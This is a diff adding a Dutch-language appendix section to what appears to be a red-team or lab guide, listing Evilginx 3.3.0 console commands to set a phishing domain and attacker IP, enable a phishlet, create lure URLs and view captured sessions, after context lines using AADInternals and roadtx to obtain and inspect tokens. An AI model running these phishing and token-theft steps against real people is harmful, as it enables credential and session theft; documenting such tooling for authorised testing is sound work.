@@ -52,3 +52,29 @@ Get-AADIntAccessTokenForIntuneMDM -PRTToken $prtToken -SaveToCache
 # Token inspecteren
 roadtx describe -f .roadtools_auth
 ```
+
+## A.4 Evilginx (Pad A)
+
+De kerncommando's in de console van Evilginx 3.3.0, gestart met `-developer`. De waarden tussen haakjes vul je zelf in.
+
+```
+# Basisconfiguratie
+config domain <domein>
+config ipv4 external <ip-van-de-attacker>
+config autocert off
+
+# Phishlet koppelen en aanzetten
+phishlets hostname <phishlet> <domein>
+phishlets enable <phishlet>
+
+# Lure maken en de URL opvragen
+lures create <phishlet>
+lures get-url <id>
+
+# Buitgemaakte sessies bekijken
+sessions
+sessions <id>
+```
+
+{: .todo }
+> Door de eigenaar van Pad A: de exacte waarden en de uitvoer van deze commando's.
